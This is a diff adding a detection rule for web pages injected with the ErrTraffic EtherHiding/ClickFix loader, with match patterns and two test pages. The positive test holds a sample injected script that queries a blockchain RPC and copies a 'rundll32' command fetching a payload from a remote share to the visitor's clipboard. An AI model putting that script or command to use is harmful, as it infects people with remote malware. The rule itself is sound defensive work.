@@ -1,0 +1,28 @@
+title: ErrTraffic v3 - EtherHiding & ClickFix Injected Web Service
+target:
+  protocol: http
+detection:
+  selection_rpc:
+    http.body|contains:
+      - 'bsc-testnet.drpc.org'
+      - 'data-seed-prebsc-1-s1.bnbchain.org'
+  selection_payload:
+    http.body|contains|all:
+      - 'eth_call'
+      - 'navigator.clipboard.writeText'
+  condition: selection_rpc and selection_payload
+identifies:
+  family: errtraffic-etherhiding
+  category: loader
+  confidence: high
+references:
+  - https://blog.sicuranext.com/one-paste-to-rule-them-all-inside-a-clickfix-etherhiding-guloader-intrusion/
+tests:
+  - name: Compromised WordPress page with ErrTraffic EtherHiding injection
+    response:
+      http.body: '<script>fetch("https://bsc-testnet.drpc.org", {method:"POST", body:JSON.stringify({method:"eth_call"})}); navigator.clipboard.writeText("rundll32.exe \\\\autum-path.vo8xalon.in.net\\share\\payload.google,#1");</script>'
+    expect: match
+  - name: Clean web page
+    response:
+      http.body: '<html><head><title>Small Business Shop</title></head><body><h1>Welcome</h1></body></html>'
+    expect: no_match
